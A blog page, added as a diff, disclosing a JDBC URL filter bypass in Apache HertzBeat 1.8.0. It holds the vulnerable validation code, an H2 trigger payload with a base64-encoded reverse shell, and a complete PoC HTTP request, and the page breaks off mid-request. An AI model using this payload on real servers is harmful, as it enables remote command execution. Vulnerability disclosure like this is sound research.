@@ -1,0 +1,752 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="分析 Apache HertzBeat 1.8.0 监控检测接口的 JDBC URL 校验绕过，通过 H2 init&#x2F;trigger 参数实现远程命令执行，并给出修复建议。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Apache HertzBeat JDBC RCE">
+<meta property="og:url" content="https://unam4.github.io/2026/12/04/Apache-HertzBeat-JDBC-RCE/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="分析 Apache HertzBeat 1.8.0 监控检测接口的 JDBC URL 校验绕过，通过 H2 init&#x2F;trigger 参数实现远程命令执行，并给出修复建议。">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-12-04T05:15:58.000Z">
+<meta property="article:modified_time" content="2026-12-04T05:15:58.000Z">
+<meta property="article:author" content="unam4">
+<meta property="article:tag" content="漏洞分析">
+<meta property="article:tag" content="漏洞复现">
+<meta name="twitter:card" content="summary_large_image">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>Apache HertzBeat JDBC RCE - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="Apache HertzBeat JDBC RCE"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2026-12-04 13:15" pubdate>
+          2026年12月4日 下午
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          143 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          2 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">Apache HertzBeat JDBC RCE</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <blockquote>
+<p><strong>免责声明</strong>：本文仅供安全研究与学习交流使用，请勿将文中技术用于未经授权的测试或攻击。文中观点仅代表作者个人，与任何组织无关。如有侵权、内容异议或其他不便，请联系作者（GitHub：<a target="_blank" rel="noopener" href="https://github.com/unam4">@unam4</a>）删除。</p>
+</blockquote>
+<h3 id="0x01-Overview"><a href="#0x01-Overview" class="headerlink" title="0x01 Overview"></a>0x01 Overview</h3><p>This issue was identified by the Secrux team via static analysis. We request a CVE assignment; this is very important to the Secrux team.</p>
+<p>Vulnerability description: A remote attacker with access to the monitor detection API can supply a crafted JDBC URL that bypasses the URL format checks and blacklist in <code>JdbcCommonCollect#constructDatabaseUrl</code>. When the backend attempts to connect, the injected H2 JDBC parameters can create and execute a malicious trigger, resulting in arbitrary command execution on the server.</p>
+<p>Affected version: hertzbeat-1.8.0</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs shell">java.sql.DriverManager:getConnection(java.lang.String,java.lang.String,java.lang.String)<br><span class="hljs-meta prompt_">[0]#</span><span class="language-bash">java.sql.DriverManager:getConnection(java.lang.String,java.lang.String,java.lang.String)</span><br><span class="hljs-meta prompt_">[1]# </span><span class="language-bash"> org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect:getConnection(java.lang.String,java.lang.String,java.lang.String,java.lang.Integer,boolean)	(JdbcCommonCollect:326)</span><br><span class="hljs-meta prompt_">[2]# </span><span class="language-bash">   org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect:collect(org.apache.hertzbeat.common.entity.message.CollectRep$MetricsData<span class="hljs-variable">$Builder</span>,org.apache.hertzbeat.common.entity.job.Metrics)	(JdbcCommonCollect:222)</span><br><span class="hljs-meta prompt_">[3]# </span><span class="language-bash">     org.apache.hertzbeat.collector.collect.AbstractCollect:collect(org.apache.hertzbeat.common.entity.message.CollectRep$MetricsData<span class="hljs-variable">$Builder</span>,org.apache.hertzbeat.common.entity.job.Metrics)	(AbstractCollect:0)</span><br><span class="hljs-meta prompt_">[4]# </span><span class="language-bash">       org.apache.hertzbeat.collector.dispatch.MetricsCollect:run()	(MetricsCollect:202)</span><br><span class="hljs-meta prompt_">[5]# </span><span class="language-bash">         org.apache.hertzbeat.collector.dispatch.MetricsCollect:&lt;init&gt;(org.apache.hertzbeat.common.entity.job.Metrics,org.apache.hertzbeat.common.timer.Timeout,org.apache.hertzbeat.collector.dispatch.CollectDataDispatch,java.lang.String,java.util.List)	(MetricsCollect:0)	!run_in_other_thread!</span><br><span class="hljs-meta prompt_">[6]# </span><span class="language-bash">           org.apache.hertzbeat.collector.dispatch.CommonDispatcher:lambda$dispatchMetricsTask<span class="hljs-variable">$1</span>(org.apache.hertzbeat.common.timer.Timeout,org.apache.hertzbeat.common.entity.job.Job,org.apache.hertzbeat.common.entity.job.Metrics)	(CommonDispatcher:202)</span><br><span class="hljs-meta prompt_">[7]# </span><span class="language-bash">             org.apache.hertzbeat.collector.dispatch.CommonDispatcher:dispatchMetricsTask(org.apache.hertzbeat.common.timer.Timeout)	(CommonDispatcher:201)	!entry!</span><br></code></pre></td></tr></table></figure>
+
+
+
+<h3 id="0x02-Analysis"><a href="#0x02-Analysis" class="headerlink" title="0x02 Analysis"></a>0x02 Analysis</h3><p>org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect#constructDatabaseUrl</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br></pre></td><td class="code"><pre><code class="hljs java">   <span class="hljs-keyword">private</span> <span class="hljs-type">String</span> <span class="hljs-title function_">constructDatabaseUrl</span><span class="hljs-params">(JdbcProtocol jdbcProtocol, String host, String port)</span> &#123;<br><span class="hljs-keyword">if</span> (Objects.nonNull(jdbcProtocol.getUrl())<br>    &amp;&amp; !Objects.equals(<span class="hljs-string">&quot;&quot;</span>, jdbcProtocol.getUrl())<br>    &amp;&amp; jdbcProtocol.getUrl().startsWith(<span class="hljs-string">&quot;jdbc&quot;</span>)) &#123;<br>    <span class="hljs-comment">// limit url length</span><br>    <span class="hljs-keyword">if</span> (jdbcProtocol.getUrl().length() &gt; <span class="hljs-number">2048</span>) &#123;<br>        <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;JDBC URL length exceeds maximum limit of 2048 characters&quot;</span>);<br>    &#125;<br>    <span class="hljs-comment">// remove special characters</span><br>    <span class="hljs-type">String</span> <span class="hljs-variable">cleanedUrl</span> <span class="hljs-operator">=</span> jdbcProtocol.getUrl().replaceAll(<span class="hljs-string">&quot;[\\x00-\\x1F\\x7F\\xA0]&quot;</span>, <span class="hljs-string">&quot;&quot;</span>);<br>    <span class="hljs-type">String</span> <span class="hljs-variable">url</span> <span class="hljs-operator">=</span> recursiveDecode(cleanedUrl);<br>    <span class="hljs-type">String</span> <span class="hljs-variable">urlLowerCase</span> <span class="hljs-operator">=</span> url.toLowerCase();<br>    <span class="hljs-comment">// url format check</span><br>    <span class="hljs-keyword">if</span> (!urlLowerCase.matches(<span class="hljs-string">&quot;^jdbc:[a-zA-Z0-9]+:([^\\s;]+)(;[^\\s;]+)*$&quot;</span>)) &#123;<br>        <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;Invalid JDBC URL format&quot;</span>);<br>    &#125;<br>    <span class="hljs-comment">// backlist check</span><br>    <span class="hljs-keyword">for</span> (String keyword : BLACK_LIST) &#123;<br>        <span class="hljs-keyword">if</span> (urlLowerCase.contains(keyword.toLowerCase())) &#123;<br>            <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;Invalid JDBC URL: contains potentially malicious parameter: &quot;</span> + keyword);<br>        &#125;<br>    &#125;<br>    <span class="hljs-comment">// universal detection</span><br>    <span class="hljs-type">String</span> <span class="hljs-variable">normalizedUrl</span> <span class="hljs-operator">=</span> urlLowerCase.replaceAll(<span class="hljs-string">&quot;[\\x00-\\x1F\\x7F\\xA0]&quot;</span>, <span class="hljs-string">&quot; &quot;</span>);<br>    <span class="hljs-comment">// universal detection of JDBC injection and deserialization attacks</span><br>    <span class="hljs-keyword">if</span> (normalizedUrl.matches(<span class="hljs-string">&quot;.*jndi\\s*[:=].*&quot;</span>)<br>        || normalizedUrl.matches(<span class="hljs-string">&quot;.*ldap\\s*[:=].*&quot;</span>)<br>        || normalizedUrl.matches(<span class="hljs-string">&quot;.*rmi\\s*[:=].*&quot;</span>)<br>        || normalizedUrl.matches(<span class="hljs-string">&quot;.*java\\s*[:=].*&quot;</span>)<br>        || normalizedUrl.matches(<span class="hljs-string">&quot;.*serialization\\s*[:=].*&quot;</span>)<br>        || normalizedUrl.matches(<span class="hljs-string">&quot;.*deserializ.*\\s*[:=].*&quot;</span>)<br>        || normalizedUrl.matches(<span class="hljs-string">&quot;.*objectinputstream\\s*[:=].*&quot;</span>)<br>        || normalizedUrl.matches(<span class="hljs-string">&quot;.*readobject\\s*[:=].*&quot;</span>)) &#123;<br>        <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;Invalid JDBC URL: contains potentially malicious JNDI or deserialization parameter&quot;</span>);<br>    &#125;<br>    <span class="hljs-comment">// universal detection of bypass</span><br>    <span class="hljs-keyword">for</span> (String pattern : UNIVERSAL_BYPASS_PATTERNS) &#123;<br>        <span class="hljs-keyword">if</span> (normalizedUrl.matches(pattern)) &#123;<br>            <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;Invalid JDBC URL: contains potentially malicious bypass pattern&quot;</span>);<br>        &#125;<br>    &#125;<br>    <span class="hljs-comment">// database platform specific bypass detection</span><br>    <span class="hljs-keyword">if</span> (jdbcProtocol.getPlatform() != <span class="hljs-literal">null</span>) &#123;<br>        <span class="hljs-type">String</span> <span class="hljs-variable">platform</span> <span class="hljs-operator">=</span> jdbcProtocol.getPlatform().toLowerCase();<br>        <span class="hljs-comment">// check for specific bypass modes on the platform</span><br>        <span class="hljs-type">String</span>[] <span class="hljs-variable">platformPatterns</span> <span class="hljs-operator">=</span> PLATFORM_BYPASS_PATTERNS.get(platform);<br>        <span class="hljs-keyword">if</span> (platformPatterns != <span class="hljs-literal">null</span>) &#123;<br>            <span class="hljs-keyword">for</span> (String pattern : platformPatterns) &#123;<br>                <span class="hljs-keyword">if</span> (normalizedUrl.matches(pattern)) &#123;<br>                    <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;Invalid &quot;</span> + platform.toUpperCase() + <span class="hljs-string">&quot; JDBC URL: contains potentially malicious bypass pattern&quot;</span>);<br>                &#125;<br>            &#125;<br>        &#125;<br>    &#125;<br>    <span class="hljs-keyword">return</span> url;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>The core problem is that the regex validation can be bypassed.</p>
+<figure class="highlight dns"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs dns">if <span class="hljs-punctuation">(</span>!urlLowerCase.matches<span class="hljs-punctuation">(</span><span class="hljs-string">&quot;^jdbc:[a-zA-Z0-9]+:([^<span class="hljs-char escape_">\\</span>s;]+)(;[^<span class="hljs-char escape_">\\</span>s;]+)*$&quot;</span><span class="hljs-punctuation">)</span><span class="hljs-punctuation">)</span> <br></code></pre></td></tr></table></figure>
+
+<p>This check blocks <code>;</code> and whitespace in the JDBC URL. Whitespace can be bypassed using <code>/**/</code>.</p>
+<p>payload</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs java">jdbc:h2:mem:test;i\nit=CRE\ATE<span class="hljs-comment">/**/TRI\GGER/**/</span>UNAM4<span class="hljs-comment">/**/BEFORE/**/</span>SELECT<span class="hljs-comment">/**/ON/**/</span>INFORMATION_SCHEMA.TABLES<span class="hljs-comment">/**/AS/**/</span>$$<span class="hljs-comment">/**/void/**/</span>UNAM4()<span class="hljs-comment">/**/throws/**/</span>Exception&#123;<span class="hljs-comment">/**/if(Runtime.getRuntime().exec(\&quot;bash\\u0020-c\\u0020&#123;echo,c2ggLWkgPiYgL2Rldi90Y3AvMTkyLjAuMi4xLzkwMDEgMD4mMQ&#125;|&#123;base64,-d&#125;|&#123;bash,-i&#125;\&quot;).isAlive())&#123;&#125;&#125;$$</span><br></code></pre></td></tr></table></figure>
+
+<p>Then, leveraging H2&#39;s parsing behavior, a backslash can be inserted into keywords to bypass the blacklist checks.</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><code class="hljs http">for (String keyword : BLACK_LIST) &#123;<br>    if (urlLowerCase.contains(keyword.toLowerCase())) &#123;<br>        throw new IllegalArgumentException(&quot;Invalid JDBC URL: contains potentially malicious parameter: &quot; + keyword);<br>    &#125;<br>&#125;<br>            String normalizedUrl = urlLowerCase.replaceAll(&quot;[\\x00-\\x1F\\x7F\\xA0]&quot;, &quot; &quot;);<br>// universal detection of JDBC injection and deserialization attacks<br>if (normalizedUrl.matches(&quot;.*jndi\\s*[:=].*&quot;)<br>    || normalizedUrl.matches(&quot;.*ldap\\s*[:=].*&quot;)<br>    || normalizedUrl.matches(&quot;.*rmi\\s*[:=].*&quot;)<br>    || normalizedUrl.matches(&quot;.*java\\s*[:=].*&quot;)<br>    || normalizedUrl.matches(&quot;.*serialization\\s*[:=].*&quot;)<br>    || normalizedUrl.matches(&quot;.*deserializ.*\\s*[:=].*&quot;)<br>    || normalizedUrl.matches(&quot;.*objectinputstream\\s*[:=].*&quot;)<br>    || normalizedUrl.matches(&quot;.*readobject\\s*[:=].*&quot;)) &#123;<br>    throw new IllegalArgumentException(&quot;Invalid JDBC URL: contains potentially malicious JNDI or deserialization parameter&quot;);<br>&#125;<br>// universal detection of bypass<br>for (String pattern : UNIVERSAL_BYPASS_PATTERNS) &#123;<br>    if (normalizedUrl.matches(pattern)) &#123;<br>        throw new IllegalArgumentException(&quot;Invalid JDBC URL: contains potentially malicious bypass pattern&quot;);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>Finally, the payload is triggered in <code>org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect#getConnection</code>.</p>
+<h3 id="0x03-PoC-Verification"><a href="#0x03-PoC-Verification" class="headerlink" title="0x03 PoC &#x2F; Verification"></a>0x03 PoC &#x2F; Verification</h3><figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/api/monitor/detect</span> <span class="hljs-meta">HTTP/2</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>&lt;target&gt;<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>1980<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>&lt;REDACTED&gt;<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br<br><span class="hljs-attribute">Priority</span><span class="hljs-punctuation">: </span>u=1, i<br><br><span class="language-perl">&#123;<span class="hljs-string">&quot;monitor&quot;</span>:&#123;<span class="hljs-string">&quot;intervals&quot;</span>:<span class="hljs-number">60</span>,<span class="hljs-string">&quot;app&quot;</span>:<span class="hljs-string">&quot;postgresql&quot;</span>,<span class="hljs-string">&quot;scrape&quot;</span>:<span class="hljs-string">&quot;static&quot;</span>,<span class="hljs-string">&quot;host&quot;</span>:<span class="hljs-string">&quot;1&quot;</span>,<span class="hljs-string">&quot;name&quot;</span>:<span class="hljs-string">&quot;Loyal_Ocelot_38FT&quot;</span>&#125;,<span class="hljs-string">&quot;collector&quot;</span>:<span class="hljs-string">&quot;&quot;</span>,<span class="hljs-string">&quot;params&quot;</span>:[&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;host&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-string">&quot;1&quot;</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;port&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">5432</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;database&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-string">&quot;postgres&quot;</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;username&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;password&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;timeout&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">6000</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;url&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-string">&quot;jdbc:h2:mem:test;i%5Cnit%3DCRE%5CATE%2F%2A%2A%2FTRI%5CGGER%2F%2A%2A<span class="hljs-variable">%2FUNAM</span>4%2F%2A%2A%2FBEFORE%2F%2A%2A%2FSELECT%2F%2A%2A%2FON%2F%2A%2A<span class="hljs-variable">%2FINFORMATION_SCHEMA</span>.TABLES%2F%2A%2A%2FAS%2F%2A%2A%2F<span class="hljs-variable">%2</span>4<span class="hljs-variable">%2</span>4%2F%2A%2A%2Fvoid%2F%2A%2A<span class="hljs-variable">%2FUNAM</span>4<span class="hljs-variable">%2</span>8<span class="hljs-variable">%2</span>9%2F%2A%2A%2Fthrows%2F%2A%2A%2FException%7B%2F%2A%2A%2Fif<span class="hljs-variable">%28Runtime</span>.getRuntime<span class="hljs-variable">%2</span>8<span class="hljs-variable">%29</span>.exec<span class="hljs-variable">%2</span>8%5C<span class="hljs-variable">%2</span>2bash%5C<span class="hljs-variable">%5Cu0020</span>-c%5C<span class="hljs-variable">%5Cu002</span>0%7Becho<span class="hljs-variable">%2Cc2ggLWkgPiYgL2Rldi90Y3AvMTkyLjAuMi4xLzkwMDEgMD</span>4mMQ%7D%7C<span class="hljs-variable">%7Bbase6</span>4<span class="hljs-variable">%2C</span>-d%7D%7C%7Bbash<span class="hljs-variable">%2C</span>-i%7D%5C<span class="hljs-variable">%2</span>2<span class="hljs-variable">%29</span>.isAlive<span class="hljs-variable">%2</span>8<span class="hljs-variable">%2</span>9<span class="hljs-variable">%2</span>9%7B%7D%7D<span class="hljs-variable">%2</span>4<span class="hljs-variable">%24</span>&quot;</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;enableSshTunnel&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:false&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshHost&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPort&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">22</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshTimeout&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">6000</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshUsername&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span 